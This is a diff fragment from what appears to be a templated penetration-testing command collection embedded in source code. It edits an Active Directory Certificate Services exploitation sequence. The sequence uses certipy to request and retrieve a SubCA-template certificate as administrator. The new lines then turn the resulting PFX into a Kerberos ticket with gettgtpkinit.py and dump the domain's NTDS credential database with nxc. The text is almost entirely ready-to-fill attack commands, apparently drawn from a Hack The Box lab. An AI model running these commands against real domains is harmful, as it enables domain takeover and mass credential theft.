@@ -398,8 +398,11 @@ certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}'  -ca '{{CA
 # retrieve the issued request
 certipy req -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -ca '{{CA-NAME}}' -dc-ip "{{RHOST}}" -template SubCA -target '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -target-ip "{{RHOST}}" -upn administrator@{{DOMAIN}}.{{ROOTDNS}} -retrieve <ticket_id>
 
-# authenticate using the administrator.pfx file, this will retrieve the administrator hash
-certipy auth -pfx administrator.pfx
+# Convert the .pfx file to .ccache, and use Kerberos to auth
+gettgtpkinit.py -cert-pfx 'administrator.pfx' 'manager'.'htb'/'administrator' 'administrator.ccache' -dc-ip {{RHOST}}
+
+# dump ntds
+nxc smb {{RHOST}} --use-kcache --ntds 
 
 ##### END EXPLOITATION`
                     },
